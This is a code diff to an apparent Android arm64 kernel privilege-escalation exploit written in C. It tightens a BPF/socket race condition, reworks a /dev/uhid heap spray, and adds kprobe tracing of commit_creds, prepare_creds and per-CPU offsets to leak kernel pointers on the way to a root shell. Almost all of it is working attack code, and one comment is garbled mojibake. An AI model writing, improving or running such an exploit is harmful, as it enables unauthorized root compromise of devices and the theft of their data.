@@ -30,6 +30,7 @@
 #include <string.h>
 #include <sys/socket.h>
 #include <sys/syscall.h>
+#include <time.h>
 #include <unistd.h>
 
 #ifndef BPF_MAXINSNS
@@ -57,7 +58,7 @@
 #define DISTINCT_PORT_GAP 4096U
 #define DISTINCT_FAST_CONNECTS 128U
 #define DISTINCT_RETAIN_TIMEOUT_MS 65000
-#define DISTINCT_MAX_X_DIVS 134U
+#define DISTINCT_MAX_X_DIVS 179U
 #define DISTINCT_DEFAULT_X_DIVS 95U
 
 static uint64_t global_deadline_ns;
@@ -73,7 +74,7 @@ static inline void cpu_relax_local(void)
 #endif
 }
 
-static uint64_t monotonic_ns(void)
+static uint64_t slow_monotonic_ns(void)
 {
 	struct timespec now;
 
@@ -83,6 +84,64 @@ static uint64_t monotonic_ns(void)
 	}
 	return (uint64_t)now.tv_sec * UINT64_C(1000000000) +
 	       (uint64_t)now.tv_nsec;
+}
+
+/* Read the architected counter directly; the race threads must not enter libc
+ * or issue a syscall merely to timestamp a barrier. */
+static uint64_t g_fast_freq;
+static uint64_t g_fast_base_ticks;
+static uint64_t g_fast_base_ns;
+static int g_fast_clock_ok;
+
+static inline uint64_t read_cntvct_el0(void)
+{
+#if defined(__aarch64__)
+	uint64_t ticks;
+
+	__asm__ __volatile__("mrs %0, cntvct_el0" : "=r" (ticks));
+	return ticks;
+#else
+	return 0;
+#endif
+}
+
+static void init_fast_clock(void)
+{
+#if defined(__aarch64__)
+	uint64_t t0 = read_cntvct_el0();
+	uint64_t n0 = slow_monotonic_ns();
+	struct timespec delay = { .tv_sec = 0, .tv_nsec = 20000000L };
+	uint64_t t1, n1, dt, dn, freq;
+
+	while (nanosleep(&delay, &delay) != 0 && errno == EINTR)
+		;
+	t1 = read_cntvct_el0();
+	n1 = slow_monotonic_ns();
+	dt = t1 - t0;
+	dn = n1 > n0 ? n1 - n0 : 0;
+	if (dt == 0 || dn < UINT64_C(5000000))
+		return;
+	freq = (uint64_t)(((__uint128_t)dt * UINT64_C(1000000000)) / dn);
+	if (freq < UINT64_C(100000) || freq > UINT64_C(1000000000))
+		return;
+	g_fast_base_ticks = t1;
+	g_fast_base_ns = n1;
+	g_fast_freq = freq;
+	__atomic_store_n(&g_fast_clock_ok, 1, __ATOMIC_RELEASE);
+#endif
+}
+
+static inline uint64_t monotonic_ns(void)
+{
+	if (!__atomic_load_n(&g_fast_clock_ok, __ATOMIC_ACQUIRE))
+		return slow_monotonic_ns();
+	{
+		uint64_t delta = read_cntvct_el0() - g_fast_base_ticks;
+		uint64_t whole = delta / g_fast_freq;
+		uint64_t rem = delta % g_fast_freq;
+		return g_fast_base_ns + whole * UINT64_C(1000000000) +
+		       (rem * UINT64_C(1000000000)) / g_fast_freq;
+	}
 }
 
 static uint64_t deadline_after_ms(unsigned int milliseconds)
@@ -345,6 +404,10 @@ static struct sock_filter *distinct_build_hot_filter(unsigned int x_divs)
 	unsigned int remaining;
 	unsigned int i;
 
+	/* The hot program has room for at most 179 DIV instructions after the
+	 * fixed P/L classifier prefix. Reject before the remaining counter wraps. */
+	if (x_divs > DISTINCT_MAX_X_DIVS)
+		return NULL;
 	program = calloc(BPF_MAXINSNS, sizeof(*program));
 	if (program == NULL)
 		return NULL;
@@ -588,6 +651,12 @@ static _Noreturn void distinct_fail(const char *reason)
 	_exit(1);
 }
 
+/* Set only around a traced final gate (never during the leak sweep). */
+static int g_trace_capture_on_root;
+static void p2_trace_capture_final_vars(int old_cpu);
+static void p2_trace_snapshot(const char *tag);
+static void p2_trace_quiesce(void);
+
 static void distinct_old_init(struct distinct_old_arg *argument,
 			      uint16_t port, int cpu)
 {
@@ -609,8 +678,6 @@ static void *distinct_old_thread(void *opaque)
 	struct sockaddr_in6 address;
 	int error_number;
 
-	(void)pthread_setname_np(pthread_self(), "distinct-old");
-	fprintf(stderr, "OLD_TID=%d\n", (int)syscall(SYS_gettid));
 	error_number = pin_current_thread(argument->cpu);
 	if (error_number != 0)
 		goto failure;
@@ -631,7 +698,6 @@ static void *distinct_old_thread(void *opaque)
 	error_number = connect_until(argument->fd, (struct sockaddr *)&address,
 				     sizeof(address),
 				     deadline_after_ms(CONNECT_TIMEOUT_MS));
-	fprintf(stderr, "OLD_CONNECT_RET=%d\n", error_number);
 	if (error_number != 0)
 		goto failure;
 	atomic_store_explicit(&argument->ready, 1, memory_order_release);
@@ -651,7 +717,6 @@ static void *distinct_old_thread(void *opaque)
 	atomic_store_explicit(&argument->armed, 1, memory_order_release);
 	argument->armed_ns = monotonic_ns();
 	error_number = send_once(argument->fd, "P", 1);
-	fprintf(stderr, "OLD_SEND_RET=%d\n", error_number);
 	if (error_number != 0)
 		atomic_store_explicit(&argument->error, error_number,
 				      memory_order_release);
@@ -769,8 +834,6 @@ static void *distinct_dual_thread(void *opaque)
 	int result;
 	int saved;
 
-	(void)pthread_setname_np(pthread_self(),
-				lane->sender ? "distinct-q" : "distinct-v");
 	lane->final_error = pin_current_thread(lane->cpu);
 	if (lane->final_error != 0)
 		goto out;
@@ -1084,10 +1147,20 @@ static int distinct_run_dual_race(const struct distinct_config *config,
 			victim_ooo_after != 0U && rmem_error == 0 &&
 			victim_rmem == 0U && victim_backlog == 0U;
 		usable_gate = root_gate;
+		/* Freeze before printing or touching /proc. A successful gate gets
+		 * its pco event from two own getuid calls, then the raw ring is saved
+		 * and only that frozen view is parsed. Workers need not stay alive:
+		 * ownership is by inherited comm, not by a later /proc task lookup. */
+		if (g_trace_capture_on_root && usable_gate)
+			p2_trace_capture_final_vars(old_cpu);
 		printf("GATE %u ooo_after=%u rmem=%u backlog=%u root=%d\n",
 		       attempt, victim_ooo_after, victim_rmem, victim_backlog,
 		       (int)root_gate);
 		fflush(stdout);
+		if (g_trace_capture_on_root && !usable_gate) {
+			p2_trace_snapshot("miss");
+			p2_trace_quiesce();
+		}
 		if (!usable_gate) {
 			goto safe_round_done;
 		}
@@ -1975,6 +2048,7 @@ static int g_uhid_fds[8192];
 static unsigned int g_uhid_count;
 static int g_uhid_prefds[8192];
 static unsigned int g_uhid_prefds_count;
+static unsigned int g_uhid_prefds_next;
 static uint64_t g_srf_node;
 static uint64_t g_srf_cred;
 static uint64_t g_srf_pcoff;
@@ -1996,6 +2070,27 @@ static void p2_print_slabinfo(const char *tag)
 }
 
 static long p2_trace_caller_tid;
+static char g_trace_own_comm[32];
+static size_t g_trace_own_comm_len;
+static unsigned int g_trace_snapshot_seq;
+
+static void p2_trace_read_comm(void)
+{
+	int fd = open("/proc/self/comm", O_RDONLY | O_CLOEXEC);
+	ssize_t got;
+
+	if (fd < 0)
+		return;
+	got = read(fd, g_trace_own_comm, sizeof(g_trace_own_comm) - 1U);
+	close(fd);
+	if (got <= 0)
+		return;
+	g_trace_own_comm[got] = '\0';
+	while (got > 0 && (g_trace_own_comm[got - 1] == '\n' ||
+			   g_trace_own_comm[got - 1] == '\r'))
+		g_trace_own_comm[--got] = '\0';
+	g_trace_own_comm_len = (size_t)got;
+}
 
 /* trace 鐞涘矂顩?token 瑜般垹顩?"distinct-old-30647"閿涘畱omm 閸欘垰鎯?'-'閿涘苯褰囬張鈧崥搴濈娑?'-' 閸氬海娈?tid */
 static bool p2_trace_tid_owner(long tid)
@@ -2023,9 +2118,18 @@ static bool p2_trace_tid_owner(long tid)
 static bool p2_trace_line_owned(const char *line)
 {
 	char head[32], *dash;
+	size_t len = g_trace_own_comm_len;
 
 	if (sscanf(line, "%31s", head) != 1)
 		return false;
+	if (len != 0) {
+		/* ftrace prints task comm verbatim. Every exploit worker inherits the
+		 * process comm; no worker renames itself or depends on its TID living
+		 * at parse time. */
+		return strncmp(head, g_trace_own_comm, len) == 0 &&
+		       head[len] == '-' && head[len + 1] >= '0' &&
+		       head[len + 1] <= '9';
+	}
 	dash = strrchr(head, '-');
 	if (dash == NULL || dash[1] == '\0')
 		return false;
@@ -2068,36 +2172,55 @@ static int p2_trace_append(const char *path, const char *s)
 
 static void p2_trace_quiesce(void)
 {
-	(void)p2_trace_write("/sys/kernel/tracing/events/irq/enable", "0");
 	(void)p2_trace_write("/sys/kernel/tracing/tracing_on", "0");
+	/* Bulk-disable the irq group, which also turns off the built-in IRQ
+	 * events. Only sbr/pcr/pco are individually re-enabled below. */
+	(void)p2_trace_write("/sys/kernel/tracing/events/irq/enable", "0");
 }
 
 static void p2_trace_clear_and_rearm(void)
 {
+	static const char *const own_events[] = {
+		"/sys/kernel/tracing/events/irq/sbr/enable",
+		"/sys/kernel/tracing/events/irq/pcr/enable",
+		"/sys/kernel/tracing/events/irq/pco/enable",
+	};
+	unsigned int i;
+
+	(void)p2_trace_write("/sys/kernel/tracing/tracing_on", "0");
 	(void)p2_trace_write("/sys/kernel/tracing/trace", "\n");
-	(void)p2_trace_write("/sys/kernel/tracing/events/irq/enable", "1");
+	for (i = 0; i < sizeof(own_events) / sizeof(own_events[0]); i++)
+		(void)p2_trace_write(own_events[i], "1");
 	(void)p2_trace_write("/sys/kernel/tracing/tracing_on", "1");
 }
 
-/* Own the XRING probe set. sbr/pcr/pco are read by our code; cc/kf/shr/kfr are
- * kept because v1 succeeded only with the original seven-probe timing envelope. */
+/* Own only the three probes whose values this build consumes. The old cc/kf/shr
+ * timing scaffold was never read and ran on every packet/kfree; it is removed
+ * from this v10 build. */
 static int p2_trace_setup(void)
 {
 	static const char *const remove_defs[] = {
 		"-:irq/cc\n", "-:irq/sbr\n", "-:irq/kf\n", "-:irq/shr\n", "-:irq/kfr\n", "-:irq/pcr\n", "-:irq/pco\n"
 	};
 	static const char *const add_defs[] = {
-		"p:irq/cc commit_creds\n",
-		"p:irq/sbr skb_rbtree_purge root=$arg1:u64 node=+0($arg1):u64 nusers=+0xec(+0($arg1)):u32 ndestr=+0x60(+0($arg1)):u64 nfclone=+0x7e(+0($arg1)):u8\n",
-		"p:irq/kf __kfree_skb skb=$arg1:u64 u=+0xec($arg1):u32 d=+0x60($arg1):u64 fr=+0x7e($arg1):u8\n",
-		"p:irq/shr skb_release_head_state skb=$arg1 destr=+0x60($arg1):u64\n",
+		"p:irq/sbr skb_rbtree_purge root=$arg1:u64 node=+0($arg1):u64\n",
 		"r:irq/pcr prepare_creds ret=$retval:u64\n",
 		"p:irq/pco __arm64_sys_getuid o0=@__per_cpu_offset:u64 o1=@__per_cpu_offset+8:u64 o2=@__per_cpu_offset+16:u64 o3=@__per_cpu_offset+24:u64 o4=@__per_cpu_offset+32:u64 o5=@__per_cpu_offset+40:u64 o6=@__per_cpu_offset+48:u64 o7=@__per_cpu_offset+56:u64 o8=@__per_cpu_offset+64:u64 o9=@__per_cpu_offset+72:u64\n"
 	};
 	const char *kp = "/sys/kernel/tracing/kprobe_events";
+	static const char *const own_events[] = {
+		"/sys/kernel/tracing/events/irq/sbr/enable",
+		"/sys/kernel/tracing/events/irq/pcr/enable",
+		"/sys/kernel/tracing/events/irq/pco/enable",
+	};
 	unsigned int i;
 	int rc = 0;
 
+	p2_trace_read_comm();
+	if (g_trace_own_comm_len == 0) {
+		fprintf(stderr, "O3X_TRACE cannot read own comm\n");
+		return -EIO;
+	}
 	(void)p2_trace_write("/sys/kernel/tracing/tracing_on", "0");
 	(void)p2_trace_write("/sys/kernel/tracing/events/irq/enable", "0");
 	for (i = 0; i < sizeof(remove_defs) / sizeof(remove_defs[0]); i++)
@@ -2106,17 +2229,24 @@ static int p2_trace_setup(void)
 		rc = p2_trace_append(kp, add_defs[i]);
 		if (rc != 0) {
 			fprintf(stderr, "O3X_TRACE add[%u] rc=%d errno=%d\n", i, rc, errno);
-			/* kfree_skb (kfr) is not traceable on this build; the original shell
-			 * script also ignored that append failure. Required probes follow it. */
-			if (i < 4)
-				continue;
 			return rc;
 		}
 	}
 	if ((rc = p2_trace_write("/sys/kernel/tracing/buffer_size_kb", "1024")) != 0 ||
-	    (rc = p2_trace_write("/sys/kernel/tracing/events/irq/enable", "1")) != 0 ||
-	    (rc = p2_trace_write("/sys/kernel/tracing/tracing_on", "1")) != 0) {
+	    (rc = p2_trace_write("/sys/kernel/tracing/events/irq/enable", "0")) != 0) {
 		fprintf(stderr, "O3X_TRACE enable rc=%d errno=%d\n", rc, errno);
+		return rc;
+	}
+	for (i = 0; i < sizeof(own_events) / sizeof(own_events[0]); i++) {
+		rc = p2_trace_write(own_events[i], "1");
+		if (rc != 0) {
+			fprintf(stderr, "O3X_TRACE own_enable[%u] rc=%d errno=%d\n",
+				i, rc, errno);
+			return rc;
+		}
+	}
+	if ((rc = p2_trace_write("/sys/kernel/tracing/tracing_on", "1")) != 0) {
+		fprintf(stderr, "O3X_TRACE on rc=%d errno=%d\n", rc, errno);
 		return rc;
 	}
 	if ((rc = p2_trace_write("/sys/kernel/tracing/trace", "\n")) != 0) {
@@ -2124,7 +2254,7 @@ static int p2_trace_setup(void)
 		return rc;
 	}
 	(void)syscall(SYS_getuid);
-	printf("O3X_TRACE probes=sbr,pcr,pco timing_extra=cc,kf,shr buffer_kb=1024 rc=0\n");
+	printf("O3X_TRACE probes=sbr,pcr,pco timing_extra=none comm=%s buffer_kb=1024 rc=0\n", g_trace_own_comm);
 	fflush(stdout);
 	return 0;
 }
@@ -2158,37 +2288,86 @@ static uint64_t p2_trace_last_u64(const char *event_tag, const char *field_name)
 	return value;
 }
 
-static uint64_t p2_trace_pco_value(int cpu)
+/* Called after a successful final gate and before its first print. Emit two
+ * own getuid events, stop recording, persist the frozen raw ring first, then
+ * parse only that frozen view. No active ring is polled for a late event. */
+static void p2_trace_capture_final_vars(int old_cpu)
 {
 	char field[32];
-	unsigned int i;
-	uint64_t value;
 
-	snprintf(field, sizeof(field), "o%d=", cpu);
-	/* ftrace publication is not guaranteed visible on the first file read.
-	 * Retrigger getuid in this task and retry for a bounded 100 ms. */
-	for (i = 0; i < 100U; i++) {
-		(void)syscall(SYS_getuid);
-		value = p2_trace_last_u64(": pco:", field);
-		if (value != 0)
-			return value;
-		usleep(1000);
-	}
-	return 0;
+	(void)syscall(SYS_getuid);
+	(void)syscall(SYS_getuid);
+	p2_trace_quiesce();
+	p2_trace_snapshot("root");
+	g_srf_node = p2_trace_last_u64(": sbr:", "node=");
+	snprintf(field, sizeof(field), "o%d=", old_cpu);
+	g_srf_pcoff = g_srf_node != 0 ? p2_trace_last_u64(": pco:", field) : 0;
+	fprintf(stderr, "TRACE_FROZEN node=%llx pcoff=%llx old_cpu=%d\n",
+		(unsigned long long)g_srf_node, (unsigned long long)g_srf_pcoff,
+		old_cpu);
 }
 
-/* Keep the ring enabled while waiting briefly for a late sbr event. */
-static uint64_t p2_trace_wait_sbr_node(unsigned int timeout_ms)
+/* Persist the complete raw ring before a later rearm can erase it or a fatal
+ * device reset can lose it. stderr gets only the compact receipt. */
+static void p2_trace_snapshot(const char *tag)
 {
-	unsigned int i;
-	uint64_t value;
-	for (i = 0; i <= timeout_ms; i++) {
-		value = p2_trace_last_u64(": sbr:", "node=");
-		if (value != 0)
-			return value;
-		usleep(1000);
+	static const char directory[] = "/data/local/tmp/o3x-143204/v10-traces";
+	char path[160];
+	unsigned char buffer[16384];
+	unsigned int sequence = ++g_trace_snapshot_seq;
+	unsigned long long total = 0;
+	int input, output, saved = 0;
+
+	(void)mkdir(directory, 0700);
+	snprintf(path, sizeof(path), "%s/final-%d-%02u-%s.log", directory,
+		 (int)getpid(), sequence, tag);
+	input = open("/sys/kernel/tracing/trace", O_RDONLY | O_CLOEXEC);
+	if (input < 0) {
+		fprintf(stderr, "TRACE_SNAPSHOT seq=%u tag=%s rc=%d stage=open input=%d\n",
+			sequence, tag, errno, errno);
+		return;
 	}
-	return 0;
+	output = open(path, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0644);
+	if (output < 0) {
+		saved = errno;
+		close(input);
+		fprintf(stderr, "TRACE_SNAPSHOT seq=%u tag=%s rc=%d stage=open output errno=%d\n",
+			sequence, tag, saved, saved);
+		return;
+	}
+	for (;;) {
+		ssize_t got = read(input, buffer, sizeof(buffer));
+		ssize_t offset = 0;
+
+		if (got < 0 && errno == EINTR)
+			continue;
+		if (got < 0) {
+			saved = errno ? errno : EIO;
+			break;
+		}
+		if (got == 0)
+			break;
+		while (offset < got) {
+			ssize_t put = write(output, buffer + offset, (size_t)(got - offset));
+			if (put < 0 && errno == EINTR)
+				continue;
+			if (put <= 0) {
+				saved = put < 0 ? (errno ? errno : EIO) : EIO;
+				break;
+			}
+			offset += put;
+			total += (unsigned long long)put;
+		}
+		if (saved != 0)
+			break;
+	}
+	if (saved == 0 && fsync(output) != 0)
+		saved = errno ? errno : EIO;
+	if (close(output) != 0 && saved == 0)
+		saved = errno ? errno : EIO;
+	close(input);
+	fprintf(stderr, "TRACE_SNAPSHOT seq=%u tag=%s rc=%d bytes=%llu path=%s\n",
+		sequence, tag, saved, total, path);
 }
 
 static int p2_own_cred_setup(void)
@@ -2316,13 +2495,16 @@ static void full_uhid_preopen(unsigned int count)
 {
 	unsigned int i;
 
-	for (i = 0; i < count && i < 8192U; i++) {
+	if (g_uhid_prefds_count >= 8192U || count > 8192U - g_uhid_prefds_count)
+		count = g_uhid_prefds_count < 8192U ? 8192U - g_uhid_prefds_count : 0U;
+	for (i = 0; i < count; i++) {
 		int fd = open("/dev/uhid", O_RDWR | O_CLOEXEC);
 		if (fd < 0)
 			break;
 		g_uhid_prefds[g_uhid_prefds_count++] = fd;
 	}
-	fprintf(stderr, "UHID_PREOPEN %u\n", g_uhid_prefds_count);
+	fprintf(stderr, "UHID_PREOPEN %u next=%u\n", g_uhid_prefds_count,
+		g_uhid_prefds_next);
 }
 
 static int full_uhid_spray_one(const unsigned char *blob, unsigned int tag)
@@ -2333,9 +2515,22 @@ static int full_uhid_spray_one(const unsigned char *blob, unsigned int tag)
 
 	if (ev == NULL)
 		return ENOMEM;
-	if (g_uhid_count < g_uhid_prefds_count) {
-		fd = g_uhid_prefds[g_uhid_count];
-		g_uhid_prefds[g_uhid_count] = -1;
+	if (g_uhid_count >= 8192U) {
+		free(ev);
+		return ENOSPC;
+	}
+	if (g_uhid_prefds_next < g_uhid_prefds_count) {
+		unsigned int index = g_uhid_prefds_next++;
+		if (index >= 8192U) {
+			free(ev);
+			return EOVERFLOW;
+		}
+		fd = g_uhid_prefds[index];
+		g_uhid_prefds[index] = -1;
+		if (fd < 0) {
+			free(ev);
+			return EBADF;
+		}
 	} else {
 		fd = open("/dev/uhid", O_RDWR | O_CLOEXEC);
 		if (fd < 0) {
@@ -2359,6 +2554,10 @@ static int full_uhid_spray_one(const unsigned char *blob, unsigned int tag)
 		close(fd);
 		return e;
 	}
+	if (g_uhid_count >= 8192U) {
+		close(fd);
+		return ENOSPC;
+	}
 	g_uhid_fds[g_uhid_count++] = fd;
 	return 0;
 }
@@ -2373,6 +2572,18 @@ static void full_uhid_release_all(void)
 		g_uhid_fds[i] = -1;
 	}
 	g_uhid_count = 0;
+	/* Pop the pool by its own cursor, never by the active-array count. Reset
+	 * both cursors after releasing; otherwise the next phase starts at the
+	 * old 4928 offset and the first out-of-bounds store aliases the count. */
+	for (i = g_uhid_prefds_next; i < g_uhid_prefds_count && i < 8192U; i++) {
+		if (g_uhid_prefds[i] >= 0)
+			close(g_uhid_prefds[i]);
+		g_uhid_prefds[i] = -1;
+	}
+	for (i = 0; i < g_uhid_prefds_count && i < 8192U; i++)
+		g_uhid_prefds[i] = -1;
+	g_uhid_prefds_count = 0;
+	g_uhid_prefds_next = 0;
 }
 
 static int full_create_queues(struct full_exploit_stage *stage)
@@ -3026,9 +3237,13 @@ static bool full_run_exploit_stage(struct full_exploit_stage *stage,
 
 	/* Only our low-volume probes are registered. Reset the ring before each hazardous gate. */
 	p2_trace_clear_and_rearm();
+	g_srf_node = 0;
+	g_srf_pcoff = 0;
+	g_trace_capture_on_root = 1;
 	error_number = distinct_run_dual_race(&config, filter, old_cpu,
 					      morph_cpu, v_cpu, q_cpu,
 					      &stage->race);
+	g_trace_capture_on_root = 0;
 	if (error_number != 0) {
 		full_cleanup_safe_final_gate_miss(stage, old_cpu,
 					  morph_cpu, v_cpu, q_cpu, false);
@@ -3040,8 +3255,6 @@ static bool full_run_exploit_stage(struct full_exploit_stage *stage,
 		distinct_fail("final gate returned without hazardous root");
 	stage->gate = true;
 	p2_print_slabinfo("post-gate");
-	g_srf_node = p2_trace_wait_sbr_node(500U);
-	g_srf_pcoff = p2_trace_pco_value(old_cpu);
 	fprintf(stderr, "SRF node=%llx pcoff=%llx cred=%llx\n",
 		(unsigned long long)g_srf_node, (unsigned long long)g_srf_pcoff,
 		(unsigned long long)g_srf_cred);
@@ -3487,12 +3700,16 @@ int main(int argc, char **argv)
 	unsigned int stage_index;
 	unsigned int leak_delay = 20U;
 	unsigned int exp_delay = 20U;
+	unsigned int x_divs_arg = DISTINCT_DEFAULT_X_DIVS;
+	unsigned int port_bias_arg = 0U;
+	unsigned long long security_arg = 0ULL;
 	unsigned int max_leak = FULL_LEAK_MAX_STAGES;
 	int cpu_ring[4];
 	int old_cpu, morph_cpu, v_cpu, q_cpu;
 
 	setvbuf(stdout, NULL, _IONBF, 0);
 	setvbuf(stderr, NULL, _IONBF, 0);
+	init_fast_clock();
 	install_signal_handlers();
 	global_deadline_ns = monotonic_ns() +
 		(uint64_t)GLOBAL_RUNTIME_SEC * UINT64_C(1000000000);
@@ -3503,13 +3720,25 @@ int main(int argc, char **argv)
 	if (argc > 1)
 		leak_delay = (unsigned int)strtoul(argv[1], NULL, 0);
 	if (argc > 2)
-		g_port_bias = (unsigned int)strtoul(argv[2], NULL, 0);
+		port_bias_arg = (unsigned int)strtoul(argv[2], NULL, 0);
 	if (argc > 3)
 		exp_delay = (unsigned int)strtoul(argv[3], NULL, 0);
 	if (argc > 4)
-		config.x_divs = (unsigned int)strtoul(argv[4], NULL, 0);
+		x_divs_arg = (unsigned int)strtoul(argv[4], NULL, 0);
 	if (argc > 5)
-		g_security_abs = strtoull(argv[5], NULL, 0);
+		security_arg = strtoull(argv[5], NULL, 0);
+	if (x_divs_arg > DISTINCT_MAX_X_DIVS) {
+		fprintf(stderr, "invalid x_divs=%u (valid 0 or 1..%u)\n",
+			x_divs_arg, DISTINCT_MAX_X_DIVS);
+		return 2;
+	}
+	if (leak_delay == 0U || leak_delay > 100000U ||
+	    exp_delay == 0U || exp_delay > 100000U) {
+		fprintf(stderr, "invalid delay leak=%u exp=%u\n", leak_delay, exp_delay);
+		return 2;
+	}
+	g_port_bias = port_bias_arg;
+	g_security_abs = (uint64_t)security_arg;
 
 	memset(&config, 0, sizeof(config));
 	config.attempts = FULL_GATE_ATTEMPTS_PER_STAGE;
@@ -3517,13 +3746,15 @@ int main(int argc, char **argv)
 	config.lead_ns = DISTINCT_DEFAULT_LEAD_NS;
 	config.q_lag_ns = DISTINCT_DEFAULT_Q_LAG_NS;
 	config.v_lag_ns = DISTINCT_DEFAULT_V_LAG_NS;
-	config.x_divs = DISTINCT_DEFAULT_X_DIVS;
+	config.x_divs = x_divs_arg;
 	config.port_offset = 0U;
 
 	distinct_choose_cpus(&old_cpu, &morph_cpu, &v_cpu, &q_cpu, &cpu_count);
-	printf("cpus=%u old=%d morph=%d v=%d q=%d leak_delay=%u exp_delay=%u bias=%u sec=%llx\n",
+	printf("cpus=%u old=%d morph=%d v=%d q=%d leak_delay=%u exp_delay=%u bias=%u x_divs=%u sec=%llx fast_clock=%d freq=%llu\n",
 	       cpu_count, old_cpu, morph_cpu, v_cpu, q_cpu, leak_delay,
-	       exp_delay, g_port_bias, (unsigned long long)g_security_abs);
+	       exp_delay, g_port_bias, config.x_divs,
+	       (unsigned long long)g_security_abs, g_fast_clock_ok,
+	       (unsigned long long)g_fast_freq);
 	if (cpu_count < 4U)
 		return 1;
 	cpu_ring[0] = old_cpu;
@@ -3539,6 +3770,8 @@ int main(int argc, char **argv)
 		fprintf(stderr, "own cred setup failed\n");
 		return 1;
 	}
+	/* Leak sweep runs with the probes quiesced. Final stages rearm per attempt. */
+	p2_trace_quiesce();
 
 	if (shell_start_helper() != 0)
 		fprintf(stderr, "note: root-shell helper unavailable\n");
